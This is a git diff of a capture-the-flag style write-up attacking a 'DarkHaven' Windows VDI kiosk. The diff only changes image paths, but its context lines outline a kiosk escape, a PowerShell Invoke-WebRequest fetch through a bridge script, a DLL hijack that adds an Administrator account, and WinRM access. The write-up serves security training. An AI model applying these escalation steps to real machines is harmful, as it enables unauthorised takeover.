@@ -59,7 +59,7 @@ PORT     STATE SERVICE
 `3389/tcp` (RDP) is our entry point into the VDI desktop, while `445/tcp` (SMB) has no accessible shares for `vdiuser`. `5985/tcp` (WinRM) gives us a direct remote management target once we escalate to an administrative account.
 
 <p align="center">
-  <img src="images/01-nmap-recon.png" width="944" alt="Nmap output showing ports 80, 445, 3389, 5985, and 8443 open on 10.1.57.119">
+  <img src="./images/01-nmap-recon.png" width="944" alt="Nmap output showing ports 80, 445, 3389, 5985, and 8443 open on 10.1.57.119">
   <br>
   <sub><i>Kali: the full-port sweep shows 3389/tcp as the route into the DarkHaven VDI desktop.</i></sub>
 </p>
@@ -92,7 +92,7 @@ KRB5_CONFIG=/tmp/nokrb5.conf xfreerdp3 -u vdiuser -p 'VDI@DH2024!' \
 The session lands in the DarkHaven Workspace HTA. The interface presents a fake file browser, a few fake applications, and an "Open Network Document" field that accepts UNC and local paths. Local drives are not mapped, and the RDS policy denies `\\tsclient\share`.
 
 <p align="center">
-  <img src="images/02-kiosk-hta-lock.png" width="900" alt="DarkHaven Workspace HTA kiosk with the Open Network Document path field">
+  <img src="./images/02-kiosk-hta-lock.png" width="900" alt="DarkHaven Workspace HTA kiosk with the Open Network Document path field">
   <br>
   <sub><i>Guest: the HTA kiosk blocks local drive access and offers only its own document path field.</i></sub>
 </p>
@@ -116,7 +116,7 @@ C:\Users\vdiuser
 </pre>
 
 <p align="center">
-  <img src="images/03-printer-dialog-escape.png" width="1100" alt="Command prompt as vdiuser showing whoami, net use with no entries, and USERPROFILE">
+  <img src="./images/03-printer-dialog-escape.png" width="1100" alt="Command prompt as vdiuser showing whoami, net use with no entries, and USERPROFILE">
   <br>
   <sub><i>Guest: the Print dialog address bar launches cmd.exe as vdiuser, while net use confirms there is no mapped drive to use for transfers.</i></sub>
 </p>
@@ -249,7 +249,7 @@ ec2amaz-0536lum\vdiuser
 </pre>
 
 <p align="center">
-  <img src="images/04-http-bridge-flag1.png" width="1100" alt="HTTP bridge session on port 8080 returning the redacted Flag 1 from the target">
+  <img src="./images/04-http-bridge-flag1.png" width="1100" alt="HTTP bridge session on port 8080 returning the redacted Flag 1 from the target">
   <br>
   <sub><i>Kali: the bridge returns the redacted Flag 1 after the poller delivers output from the vdiuser session.</i></sub>
 </p>
@@ -611,7 +611,7 @@ bash loot/bridge.sh "powershell -NoP -c \"Invoke-WebRequest -UseBasicParsing htt
 </pre>
 
 <p align="center">
-  <img src="images/05-service-and-acl-enum.png" width="1200" alt="DH_KioskMonitor unquoted path, DarkhavenTools ACL showing Users can write, and DarkhavenHealthCheck task details">
+  <img src="./images/05-service-and-acl-enum.png" width="1200" alt="DH_KioskMonitor unquoted path, DarkhavenTools ACL showing Users can write, and DarkhavenHealthCheck task details">
   <br>
   <sub><i>Guest/Kali: the monitor service runs from an unquoted path, and the tools directory is writable by standard users.</i></sub>
 </p>
@@ -778,7 +778,7 @@ share/dhlog.dll: PE32+ executable for MS Windows 5.02 (DLL), x86-64, 19 sections
 `PE32+` is the 64-bit PE format (the plus sign is not cosmetic). The health-check binary's PE header says PE32 and Mono/.Net, but its strings import `LoadLibraryA` and the x64 DLL loaded successfully into the task process. Matching the process that calls `LoadLibraryA` matters for a plugin hijack; a 32-bit DLL will not load into a 64-bit process.
 
 <p align="center">
-  <img src="images/06-x64-dll-hijack.png" width="1260" alt="Compiling the x64 dhlog.dll, confirming PE32+ x86-64, and the Administrator-context NetUserAdd success">
+  <img src="./images/06-x64-dll-hijack.png" width="1260" alt="Compiling the x64 dhlog.dll, confirming PE32+ x86-64, and the Administrator-context NetUserAdd success">
   <br>
   <sub><i>Kali: the x64 DLL is staged into C:\DarkhavenTools\logs and loaded by the Administrator-context task within 60 seconds.</i></sub>
 </p>
@@ -901,7 +901,7 @@ WINRM                    10.1.57.119     5985   EC2AMAZ-0536LUM  The command com
 </pre>
 
 <p align="center">
-  <img src="images/07-winrm-admin-proof.png" width="1400" alt="nxc winrm output confirming Syntropy is in Administrators on EC2AMAZ-0536LUM">
+  <img src="./images/07-winrm-admin-proof.png" width="1400" alt="nxc winrm output confirming Syntropy is in Administrators on EC2AMAZ-0536LUM">
   <br>
   <sub><i>Kali: nxc confirms the new local admin over WinRM with (Pwn3d!) and lists Syntropy in Administrators.</i></sub>
 </p>
